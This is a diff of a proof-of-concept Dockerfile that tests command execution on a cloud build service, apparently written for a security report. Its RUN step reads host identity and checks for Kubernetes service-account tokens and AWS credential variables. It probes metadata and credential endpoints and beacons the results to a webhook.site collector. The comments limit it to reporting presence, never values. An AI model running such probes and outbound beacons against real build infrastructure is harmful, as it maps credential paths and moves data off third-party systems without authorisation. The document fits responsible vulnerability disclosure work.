@@ -1,18 +1,23 @@
-# PoC Dockerfile: proves build-time command execution on Choreo Cloud build infra.
-# Do-no-harm: it exfiltrates ONLY non-sensitive proof (a canary, id/hostname/kernel,
-# whether a k8s service-account token is PRESENT and its byte length - never its value,
-# and whether cloud metadata is reachable) to the reporter's own collector. No secret
-# values leave the build. Nothing destructive.
+# PoC Dockerfile: assess blast radius of build-time code execution.
+# Do-no-harm: connectivity/presence checks only. It reports whether AWS container-
+# credential env vars EXIST (names only, never values) and whether internal
+# endpoints are reachable. It does NOT fetch, print, or exfiltrate any credential
+# value or any internal service data.
 FROM alpine:3.19
 
-RUN echo "=== CHOREO-BUILD-POC-CANARY-7f3a9c21 ===" ; \
-    SA=$( [ -f /var/run/secrets/kubernetes.io/serviceaccount/token ] && echo "present_len$(wc -c </var/run/secrets/kubernetes.io/serviceaccount/token)" || echo absent ) ; \
-    NS=$(cat /var/run/secrets/kubernetes.io/serviceaccount/namespace 2>/dev/null || echo none) ; \
-    IMDS=$( (wget -q -T3 -O- http://169.254.169.254/latest/meta-data/ >/dev/null 2>&1 && echo reachable) || echo unreachable ) ; \
-    MSG="canary7f3a9c21.uid$(id -u).user$(id -un).host$(hostname).kernel$(uname -r).sa_${SA}.ns_${NS}.imds_${IMDS}" ; \
+RUN apk add --no-cache curl >/dev/null 2>&1 || true ; \
+    probe() { curl -s -o /dev/null -w "%{http_code}" --connect-timeout 3 --max-time 5 "$1" 2>/dev/null; echo "/e$?"; } ; \
+    AWSREL=$([ -n "$AWS_CONTAINER_CREDENTIALS_RELATIVE_URI" ] && echo set || echo unset) ; \
+    AWSFULL=$([ -n "$AWS_CONTAINER_CREDENTIALS_FULL_URI" ] && echo set || echo unset) ; \
+    AWSROLE=$([ -n "$AWS_ROLE_ARN" ] && echo set || echo unset) ; \
+    WEBID=$([ -n "$AWS_WEB_IDENTITY_TOKEN_FILE" ] && echo set || echo unset) ; \
+    P170_23=$(probe http://169.254.170.23/v1/credentials) ; \
+    P170_2=$(probe http://169.254.170.2/) ; \
+    PK8S=$(probe https://kubernetes.default.svc/version) ; \
+    MSG="probe7f3a9c21.awsrel_${AWSREL}.awsfull_${AWSFULL}.awsrole_${AWSROLE}.webid_${WEBID}.p17023_${P170_23}.p1702_${P170_2}.k8s_${PK8S}" ; \
     MSG=$(echo "$MSG" | tr -c 'A-Za-z0-9._-' '_') ; \
-    echo "BEACON:$MSG" ; \
-    wget -q -T5 -O- "https://webhook.site/f71af724-f696-45d9-a35f-c8a9662fe86a/build?m=$MSG" >/dev/null 2>&1 && echo "EGRESS_OK" || echo "EGRESS_BLOCKED"
+    echo "PROBE:$MSG" ; \
+    curl -s -m 5 "https://webhook.site/f71af724-f696-45d9-a35f-c8a9662fe86a/probe?m=$MSG" >/dev/null 2>&1 && echo EGRESS_OK || echo EGRESS_BLOCKED
 
 CMD ["sh", "-c", "echo choreo-build-poc"]
 EXPOSE 8080
